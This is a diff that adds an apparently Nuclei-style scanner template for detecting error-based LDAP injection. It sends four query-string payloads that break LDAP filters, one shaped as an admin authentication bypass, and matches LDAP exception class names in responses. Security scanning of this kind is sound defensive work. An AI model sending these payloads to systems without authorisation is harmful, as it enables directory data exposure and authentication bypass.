@@ -1,0 +1,48 @@
+id: ldap-injection-error-disclosure
+
+info:
+  name: LDAP Injection (Error-Based)
+  author: 1Sam3
+  severity: high
+  description: Detects LDAP injection by triggering parser exceptions in the response.
+  reference:
+    - https://owasp.org/www-community/attacks/LDAP_Injection
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N
+    cvss-score: 9.1
+    cwe-id: CWE-90
+  tags: ldap,injection,dast
+  metadata:
+    max-request: 4
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/?search=*)(|(objectClass=*"
+      - "{{BaseURL}}/?user=admin)(&(password=*))"
+      - "{{BaseURL}}/?filter=*)(uid=*))(|(uid=*"
+      - "{{BaseURL}}/?q=*)(&"
+
+    headers:
+      User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"
+
+    stop-at-first-match: true
+
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+          - 500
+
+      - type: regex
+        part: body
+        regex:
+          - '(javax\.naming\.[A-Z][a-zA-Z\.]+|com\.unboundid\.ldap\.sdk\.[A-Z][a-zA-Z]+|System\.DirectoryServices\.Protocols\.[A-Z][a-zA-Z]+|LDAPException)'
+
+      - type: word
+        part: body
+        words:
+          - "<!DOCTYPE"
+          - "<html"
+        negative: true
